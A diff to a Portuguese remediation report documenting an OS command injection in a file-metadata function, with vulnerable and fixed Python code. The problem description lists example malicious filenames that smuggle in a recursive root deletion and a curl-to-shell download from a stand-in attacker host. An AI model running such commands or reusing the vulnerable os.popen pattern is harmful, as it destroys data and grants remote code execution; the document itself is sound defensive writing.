@@ -75,7 +75,48 @@ O `prepare_query` em `utils.py` foi mantido mas já não é usado — devolve `s
 
 ---
 
-## V-02 — OS Command Injection
+## V-02 — OS Command Injection ✅
+ 
+**Problema:**
+A função `extract_metadata` em `app.py` construía um comando shell por concatenação de strings (via `utils.build`) e executava-o com `os.popen()`. O `filename` vinha do caminho do ficheiro guardado em disco, que por sua vez derivava do nome original enviado pelo utilizador. Um atacante poderia enviar um ficheiro com nome como `foo; rm -rf /` ou `$(curl attacker.com/shell.sh | sh)` e executar código arbitrário no servidor.
+ 
+```python
+# Antes — app.py
+def extract_metadata(filename):
+    cmd = utils.build("stat ", str(filename), " 2>&1")
+    return utils.call(cmd)
+ 
+# utils.py
+def call(cmd):
+    return os.popen(cmd).read()
+ 
+def build(*args):
+    return " ".join(args)
+```
+ 
+**Fix:**
+Substituído `os.popen()` por `subprocess.run()` com uma **lista de argumentos** (`shell=False` por omissão). O nome do ficheiro é passado como argumento direto ao processo `stat`, nunca interpretado pelo shell — a injeção torna-se impossível independentemente do conteúdo do nome.
+ 
+```python
+# Depois — app.py
+import subprocess
+ 
+def extract_metadata(filename):
+    try:
+        result = subprocess.run(
+            ["stat", str(filename)],
+            capture_output=True,
+            text=True,
+            timeout=5,
+        )
+        return result.stdout + result.stderr
+    except Exception:
+        return ""
+```
+ 
+As funções `build` e `call` em `utils.py` ficam agora sem uso (podem ser removidas numa limpeza futura a par de `prepare_query`).
+ 
+**Ficheiros:** `app.py`
 
 ---
 
